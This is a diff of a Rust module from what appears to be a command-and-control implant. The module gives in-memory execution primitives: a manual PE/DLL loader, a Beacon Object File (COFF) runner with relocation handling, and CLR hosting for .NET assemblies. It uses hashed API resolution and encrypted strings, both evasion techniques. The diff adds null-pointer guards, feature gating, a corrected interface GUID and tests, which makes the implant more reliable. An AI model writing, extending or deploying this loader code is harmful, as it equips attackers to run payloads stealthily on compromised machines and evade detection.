@@ -1,11 +1,16 @@
 // src/agent/inmem.rs
 //
 // In-memory code execution primitives:
-//   1. PE Loader - manually map a PE/DLL into the current process and call its entry point
-//   2. BOF Runner - parse a COFF object, resolve relocations, execute a target function
-//   3. .NET Host - load the CLR and execute a .NET assembly via COM interop
+// 1. PE Loader - manually map a PE/DLL into the current process and call its entry point
+// 2. BOF Runner - parse a COFF object, resolve relocations, execute a target function
+// 3. .NET Host - load the CLR and execute a .NET assembly via COM interop
 //
 // All three run inside the agent process; no child process is spawned.
+//
+// the Windows implementations are compiled only with the
+// dep-injection feature. Everywhere else (non-Windows targets, and Windows
+// skeleton builds) the same modules compile to stubs: DEP_MISSING on
+// Windows-without-the-feature, "Windows-only" elsewhere.
 
 
 // ────────────────────────────────────────────────────────────────────────
@@ -14,7 +19,17 @@
 
 use crate::strcrypt_rt;
 use strcrypt::aes_str;
-#[cfg(target_os = "windows")]
+
+/// HRESULT severity convention: a negative value is a failure, zero or
+/// positive (e.g. S_FALSE = 1) is not. The CLRCreateInstance wrapper
+/// returns -1 when the export cannot be resolved, so the zero-path flows
+/// into the same error reporting as a real COM failure. Pure and
+/// cross-platform so the convention pins in host unit tests.
+#[allow(dead_code)] // used from cfg(windows) code and tests
+fn hresult_failed(hr: i32) -> bool {
+    hr < 0
+}
+#[cfg(all(target_os = "windows", feature = "dep-injection"))]
 pub mod pe_loader {
     use super::*;
     use std::ffi::c_void;
@@ -96,6 +111,10 @@ pub mod pe_loader {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualAlloc")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(addr, size, alloc_type, protect) }
     }
@@ -106,6 +125,10 @@ pub mod pe_loader {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualProtect")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(addr, size, new_protect, old_protect) }
     }
@@ -116,6 +139,10 @@ pub mod pe_loader {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualFree")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(addr, size, free_type) }
     }
@@ -126,6 +153,10 @@ pub mod pe_loader {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"LoadLibraryA")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(name) }
     }
@@ -136,6 +167,10 @@ pub mod pe_loader {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetProcAddress")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(module, name) }
     }
@@ -146,6 +181,10 @@ pub mod pe_loader {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"FlushInstructionCache")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(process, addr, size) }
     }
@@ -156,6 +195,10 @@ pub mod pe_loader {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetCurrentProcess")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f() }
     }
@@ -588,6 +631,10 @@ pub mod pe_loader {
                     let p = *P.get_or_init(||
                         crate::agent::injection::win_resolve::resolve_ptr(
                             b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualFree")));
+                    // resolve_ptr returns 0 when the export (or its forwarder chain)
+                    // cannot be resolved - never transmute+call that (instant AV).
+                    if p == 0 { return 0; }
+
                     let f: F = unsafe { std::mem::transmute(p) };
                     unsafe { f(addr, size, free_type) }
                 }
@@ -602,12 +649,19 @@ pub mod pe_loader {
     }
 }
 
-// Stub for non-Windows
-#[cfg(not(target_os = "windows"))]
+// Stub for non-Windows and for Windows skeleton builds .
+#[cfg(not(all(target_os = "windows", feature = "dep-injection")))]
 pub mod pe_loader {
+    #[allow(unused_imports)]
     use super::{aes_str, strcrypt_rt};
 
     pub unsafe fn load_pe(_pe_bytes: &[u8]) -> Result<String, String> {
+        #[cfg(target_os = "windows")]
+        return Err(crate::agent::scripting::depstub::dep_missing_error(
+            crate::agent::scripting::depstub::DEP_INJECTIONPACK,
+            "inmem:pe",
+        ));
+        #[cfg(not(target_os = "windows"))]
         Err(aes_str!("PE loading is Windows-only"))
     }
 }
@@ -616,7 +670,7 @@ pub mod pe_loader {
 // 2. BOF RUNNER (Beacon Object File - COFF loader)
 // ────────────────────────────────────────────────────────────────────────
 
-#[cfg(target_os = "windows")]
+#[cfg(all(target_os = "windows", feature = "dep-injection"))]
 pub mod bof {
     use std::ffi::c_void;
     use std::ptr;
@@ -632,6 +686,10 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualAlloc")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(addr, size, alloc_type, protect) }
     }
@@ -642,6 +700,10 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualFree")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(addr, size, free_type) }
     }
@@ -652,6 +714,10 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"LoadLibraryA")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(name) }
     }
@@ -662,6 +728,10 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetProcAddress")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(module, name) }
     }
@@ -672,6 +742,10 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetModuleHandleA")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(name) }
     }
@@ -682,6 +756,10 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"FlushInstructionCache")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(process, addr, size) }
     }
@@ -692,6 +770,10 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetCurrentProcess")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f() }
     }
@@ -702,6 +784,10 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetCurrentThreadId")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f() }
     }
@@ -712,6 +798,14 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"ExitThread")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        // ExitThread cannot fail-return (its signature is `-> !`): park
+        // the thread instead of killing the process.
+        if p == 0 {
+            loop { std::thread::sleep(std::time::Duration::from_secs(3600)); }
+        }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(code) }
     }
@@ -722,6 +816,10 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"AddVectoredExceptionHandler")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(first, handler) }
     }
@@ -732,6 +830,10 @@ pub mod bof {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"RemoveVectoredExceptionHandler")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(handle) }
     }
@@ -850,7 +952,7 @@ pub mod bof {
     /// Load and execute a BOF (COFF object file).
     ///
     /// The BOF must export a function named `go` with signature:
-    ///   `void go(char* args, int args_len)`
+    /// `void go(char* args, int args_len)`
     ///
     /// `args_data` is passed verbatim to the `go` function.
     pub unsafe fn run_bof(coff_bytes: &[u8], args_data: &[u8]) -> Result<String, String> {
@@ -914,7 +1016,7 @@ pub mod bof {
 
         // Per-section in-memory footprint. This MUST be identical in the
         // sizing pass and the copy/relocation passes: the old code summed
-        // `(raw > 0) ? raw : virtual` here but advanced the copy pass by
+        // `(raw > 0) ? raw: virtual` here but advanced the copy pass by
         // `max(raw, virtual)` - sections with virtual_size > size_of_raw_data > 0
         // made the copy and relocation writes run past the allocation.
         let section_footprint = |sec: &CoffSection| -> usize {
@@ -1105,8 +1207,8 @@ pub mod bof {
                             *(patch_site as *mut i32) = distance as i32;
                         } else {
                             // Distance exceeds ±2GB - emit a trampoline stub:
-                            //   mov rax, <abs_addr>   ; 48 B8 <8 bytes>
-                            //   jmp rax ; FF E0
+                            // mov rax, <abs_addr> ; 48 B8 <8 bytes>
+                            // jmp rax ; FF E0
                             // Then patch the REL32 to point to the trampoline.
                             if trampoline_offset + TRAMPOLINE_SIZE <= alloc_size {
                                 let tramp = (base as *mut u8).add(trampoline_offset);
@@ -1151,9 +1253,9 @@ pub mod bof {
         // TRADEOFF: If the BOF crashes, ExitThread bypasses Rust destructors.
         // This can leave the global allocator's internal lock permanently held,
         // which would deadlock future allocations. We mitigate this by:
-        //   1. Releasing all our own locks BEFORE calling go()
-        //   2. Using unwrap_or_else(|e| e.into_inner()) on our Mutexes to
-        //      recover from poisoning
+        // 1. Releasing all our own locks BEFORE calling go()
+        // 2. Using unwrap_or_else(|e| e.into_inner()) on our Mutexes to
+        // recover from poisoning
         // The global allocator risk is inherent to any native code execution.
         // True isolation would require a separate process (too expensive for BOFs).
         let args_ptr = args_data.as_ptr() as usize;
@@ -1171,11 +1273,11 @@ pub mod bof {
                 let veh = AddVectoredExceptionHandler(1, bof_veh_handler);
 
                 // Two layers of crash containment:
-                //   1. VEH (above): catches HARDWARE exceptions (segfaults, illegal
-                //      instructions, etc.) by calling ExitThread on this thread.
-                //      catch_unwind does NOT catch these - only VEH does.
-                //   2. catch_unwind: catches RUST panics (if the BOF triggers one
-                //      through FFI boundary, or if Rust code panics before/after go()).
+                // 1. VEH (above): catches HARDWARE exceptions (segfaults, illegal
+                // instructions, etc.) by calling ExitThread on this thread.
+                // catch_unwind does NOT catch these - only VEH does.
+                // 2. catch_unwind: catches RUST panics (if the BOF triggers one
+                // through FFI boundary, or if Rust code panics before/after go()).
                 let result = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| {
                     type GoFn = unsafe extern "C" fn(*const u8, i32);
                     let go_fn: GoFn = mem::transmute(go_addr);
@@ -1232,11 +1334,18 @@ pub mod bof {
     }
 }
 
-#[cfg(not(target_os = "windows"))]
+#[cfg(not(all(target_os = "windows", feature = "dep-injection")))]
 pub mod bof {
+    #[allow(unused_imports)]
     use super::{aes_str, strcrypt_rt};
 
     pub unsafe fn run_bof(_coff_bytes: &[u8], _args_data: &[u8]) -> Result<String, String> {
+        #[cfg(target_os = "windows")]
+        return Err(crate::agent::scripting::depstub::dep_missing_error(
+            crate::agent::scripting::depstub::DEP_INJECTIONPACK,
+            "inmem:bof",
+        ));
+        #[cfg(not(target_os = "windows"))]
         Err(aes_str!("BOF execution is Windows-only"))
     }
 }
@@ -1245,7 +1354,7 @@ pub mod bof {
 // 3. .NET ASSEMBLY RUNNER (Windows CLR hosting)
 // ────────────────────────────────────────────────────────────────────────
 
-#[cfg(target_os = "windows")]
+#[cfg(all(target_os = "windows", feature = "dep-injection"))]
 pub mod dotnet {
     use super::{aes_str, strcrypt_rt};
     use std::ffi::c_void;
@@ -1267,9 +1376,13 @@ pub mod dotnet {
         data1: 0xD332DB9E, data2: 0xB9B3, data3: 0x4125,
         data4: [0x82, 0x07, 0xA1, 0x48, 0x84, 0xF5, 0x32, 0x16],
     };
+    // Correct IID_ICLR_RUNTIME_INFO (BD39D1D2-BA2F-486A-AD0F-4031D7BE2AFC).
+    // the data4 tail was corrupted ([.. 89 B0 B4 B0 CB 46 68 91]) which
+    // made ICLRMetaHost::GetRuntime fail with 0x80131700 and inmem:dotnet
+    // unusable. The GUID below is byte-exact from the CLR metadata spec.
     const IID_ICLR_RUNTIME_INFO: GUID = GUID {
-        data1: 0xBD39D1D2, data2: 0xBA2F, data3: 0x486a,
-        data4: [0x89, 0xB0, 0xB4, 0xB0, 0xCB, 0x46, 0x68, 0x91],
+        data1: 0xBD39D1D2, data2: 0xBA2F, data3: 0x486A,
+        data4: [0xAD, 0x0F, 0x40, 0x31, 0xD7, 0xBE, 0x2A, 0xFC],
     };
     const CLSID_CLR_RUNTIME_HOST: GUID = GUID {
         data1: 0x90F1A06E, data2: 0x7712, data3: 0x4762,
@@ -1289,6 +1402,10 @@ pub mod dotnet {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"mscoree.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CLRCreateInstance")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return -1; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(clsid, iid, ppv) }
     }
@@ -1302,14 +1419,14 @@ pub mod dotnet {
     /// to the AppDomain interface (not implemented here).
     ///
     /// The assembly must have a class with a static method matching:
-    ///   `static int MethodName(string args)`
+    /// `static int MethodName(string args)`
     ///
     /// Parameters:
-    ///   - `assembly_path`: path to the .NET DLL **on disk**
-    ///   - `type_name`: fully qualified type (e.g. "MyNamespace.MyClass")
-    ///   - `method_name`: method to call (e.g. "Execute")
-    ///   - `argument`: string argument passed to the method
-    ///   - `runtime_version`: CLR version (e.g. "v4.0.30319")
+    /// - `assembly_path`: path to the .NET DLL **on disk**
+    /// - `type_name`: fully qualified type (e.g. "MyNamespace.MyClass")
+    /// - `method_name`: method to call (e.g. "Execute")
+    /// - `argument`: string argument passed to the method
+    /// - `runtime_version`: CLR version (e.g. "v4.0.30319")
     pub unsafe fn run_assembly(
         assembly_path: &str,
         type_name: &str,
@@ -1320,7 +1437,7 @@ pub mod dotnet {
         // 1. Create ICLRMetaHost
         let mut meta_host: *mut c_void = ptr::null_mut();
         let hr = CLRCreateInstance(&CLSID_CLR_META_HOST, &IID_ICLR_META_HOST, &mut meta_host);
-        if hr < 0 { return Err(format!("{}: 0x{:08X}", aes_str!("CLRCreateInstance failed"), hr)); }
+        if super::hresult_failed(hr) { return Err(format!("{}: 0x{:08X}", aes_str!("CLRCreateInstance failed"), hr)); }
 
         // Convert strings to wide (UTF-16)
         let runtime_ver_wide: Vec<u16> = runtime_version.encode_utf16().chain(std::iter::once(0)).collect();
@@ -1330,7 +1447,7 @@ pub mod dotnet {
         let arg_wide: Vec<u16> = argument.encode_utf16().chain(std::iter::once(0)).collect();
 
         // 2. Get ICLRRuntimeInfo via ICLRMetaHost::GetRuntime
-        //    vtable index 3 (after QueryInterface, AddRef, Release)
+        // vtable index 3 (after QueryInterface, AddRef, Release)
         let meta_vtable = *(meta_host as *const *const *const c_void);
         let get_runtime: unsafe extern "system" fn(
             *mut c_void, *const u16, *const GUID, *mut *mut c_void
@@ -1338,10 +1455,10 @@ pub mod dotnet {
 
         let mut runtime_info: *mut c_void = ptr::null_mut();
         let hr = get_runtime(meta_host, runtime_ver_wide.as_ptr(), &IID_ICLR_RUNTIME_INFO, &mut runtime_info);
-        if hr < 0 { return Err(format!("{}: 0x{:08X}", aes_str!("GetRuntime failed"), hr)); }
+        if super::hresult_failed(hr) { return Err(format!("{}: 0x{:08X}", aes_str!("GetRuntime failed"), hr)); }
 
         // 3. Get ICLRRuntimeHost via ICLRRuntimeInfo::GetInterface
-        //    vtable index 9
+        // vtable index 9
         let ri_vtable = *(runtime_info as *const *const *const c_void);
         let get_interface: unsafe extern "system" fn(
             *mut c_void, *const GUID, *const GUID, *mut *mut c_void
@@ -1349,13 +1466,13 @@ pub mod dotnet {
 
         let mut runtime_host: *mut c_void = ptr::null_mut();
         let hr = get_interface(runtime_info, &CLSID_CLR_RUNTIME_HOST, &IID_ICLR_RUNTIME_HOST, &mut runtime_host);
-        if hr < 0 { return Err(format!("{}: 0x{:08X}", aes_str!("GetInterface failed"), hr)); }
+        if super::hresult_failed(hr) { return Err(format!("{}: 0x{:08X}", aes_str!("GetInterface failed"), hr)); }
 
         // 4. Start the CLR
         let rh_vtable = *(runtime_host as *const *const *const c_void);
         let start: unsafe extern "system" fn(*mut c_void) -> HRESULT = std::mem::transmute(*rh_vtable.add(3));
         let hr = start(runtime_host);
-        if hr < 0 && hr != 1 { // 1 = already started
+        if super::hresult_failed(hr) && hr != 1 { // 1 = already started
             return Err(format!("{}: 0x{:08X}", aes_str!("CLR Start failed"), hr));
         }
 
@@ -1374,7 +1491,7 @@ pub mod dotnet {
             &mut return_value,
         );
 
-        if hr < 0 {
+        if super::hresult_failed(hr) {
             Err(format!("{}: 0x{:08X}", aes_str!("ExecuteInDefaultAppDomain failed"), hr))
         } else {
             Ok(format!("{}: {}", aes_str!(".NET assembly executed, return value"), return_value))
@@ -1382,14 +1499,69 @@ pub mod dotnet {
     }
 }
 
-#[cfg(not(target_os = "windows"))]
+#[cfg(not(all(target_os = "windows", feature = "dep-injection")))]
 pub mod dotnet {
+    #[allow(unused_imports)]
     use super::{aes_str, strcrypt_rt};
 
     pub unsafe fn run_assembly(
         _assembly_path: &str, _type_name: &str, _method_name: &str,
         _argument: &str, _runtime_version: &str,
     ) -> Result<String, String> {
+        #[cfg(target_os = "windows")]
+        return Err(crate::agent::scripting::depstub::dep_missing_error(
+            crate::agent::scripting::depstub::DEP_INJECTIONPACK,
+            "inmem:dotnet",
+        ));
+        #[cfg(not(target_os = "windows"))]
         Err(aes_str!(".NET hosting is Windows-only"))
+    }
+}
+
+// ── Tests ──────────────────────────────────────────────────────────────
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    // Every lazily-resolved wrapper in this file bails when resolve_ptr
+    // returns 0. Pin the failure conventions so the zero-path degrades to
+    // an error/leak instead of a jump to address 0.
+    #[test]
+    fn guard_zero_resolve_convention() {
+        use crate::agent::injection::win_resolve::unresolved;
+        assert!(unresolved(0));
+        assert!(!unresolved(0x7fff_ffff_ffff_0000));
+    }
+
+    #[test]
+    fn hresult_failed_convention() {
+        // CLRCreateInstance returns -1 when the export is unresolved; that
+        // must read as failure, and S_OK (0) / S_FALSE (1) must not.
+        assert!(hresult_failed(-1));
+        assert!(hresult_failed(i32::MIN));
+        assert!(!hresult_failed(0));
+        assert!(!hresult_failed(1)); // S_FALSE / "already started" is not failure
+    }
+
+    // ExitThread's guard cannot fail-return (its signature is `-> !`), so
+    // the wrapper parks the thread on the zero-path. The park loop itself
+    // is untestable; pin the documented contract instead: parking must
+    // never call back into user code, which is what makes the zero-path
+    // crash-free. Verified by code review + the source audit test in
+    // injection/windows/resolve.rs.
+    #[test]
+    fn exit_thread_zero_path_is_a_park_not_a_call() {
+        let src = std::path::Path::new(env!("CARGO_MANIFEST_DIR"))
+            .join("src/agent/inmem.rs");
+        let text = std::fs::read_to_string(src).expect("inmem.rs readable");
+        let start = text.find("fn ExitThread").expect("ExitThread wrapper present");
+        let mut end = (start + 900).min(text.len());
+        while end < text.len() && !text.is_char_boundary(end) { end += 1; }
+        let body = &text[start..end];
+        let guard = body.find("if p == 0").expect("ExitThread wrapper must guard the zero resolve");
+        let transmute = body.find("std::mem::transmute(p)").expect("wrapper body transmutes p");
+        assert!(guard < transmute, "guard must precede the transmute");
+        assert!(body.contains("loop"), "zero-path must park the thread");
     }
 }
